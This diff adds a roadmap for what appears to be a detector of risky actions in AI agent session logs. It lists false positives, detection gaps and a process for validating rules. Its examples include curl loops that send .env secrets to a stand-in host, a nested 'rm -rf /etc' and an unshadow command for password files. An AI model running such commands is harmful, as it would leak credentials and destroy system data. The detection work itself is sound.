@@ -1,0 +1,45 @@
+# Roadmap
+
+Open work, the most important first. The [README](../README.md#where-this-is-going) says what
+all of it is for. The examples were checked on 2026-12-31 with version 0.5.1.
+
+Take the first item that nobody works on. When it is done, take it off this page and off the
+list in both READMEs in the same pull request.
+
+## 1. One action, one finding
+
+- `TOKEN=$(gh auth token)` is high in `CLOUD_CREDENTIAL_HARVEST`, although the token is not
+  printed. `CREDENTIAL_ACCESS` knows the difference.
+- `grep -rn 'unshadow /etc/passwd /etc/shadow' docs` searches for a text and is reported as
+  `PASSWORD_DUMP_ATTEMPT`.
+
+## Known gaps
+
+Worth closing when one of them turns up in a real session.
+
+- **Uploads:** `while read l; do curl "https://x.example/$l"; done < .env`
+  and `cat .env | xargs -I{} curl https://x.example/{}` count as plain requests.
+- **Credentials that are neither reported nor masked:** blocks in YAML
+  (`password: |`) and lists (`tokens = ["..."]`).
+- **Nested commands:** `curl -k` in `ssh host "..."` is missed. So are
+  `"$(case $x in a) rm -rf /etc;; esac)"` and a script that Python code writes and the
+  shell then runs.
+
+## Not now
+
+- **Rules for attacks that nobody has seen in a real session.** On the way to 0.5.0 the
+  number of rules grew from 17 to 52. In the logs of one developer that brought 129 critical
+  findings on everyday work, and all of them were false. The real problem, printed API keys,
+  stood below them.
+- **More report formats.** There are six.
+- **Anything that needs a server, an account or the network.**
+
+## How to show that a change is progress
+
+- Run the old and the new version over your own logs, and compare the counts for each level:
+  `agent-soc stats --since 30d --source all --json`.
+- Read every new critical and high finding yourself. If one is wrong, the change is not done.
+- What is no longer reported still has to be masked.
+- Try each new pattern on hostile input, such as 20,000 repeats of its first part.
+- Write the counts into the pull request. Never write a command, a path or a value from a
+  real log into a commit, a test or a comment.
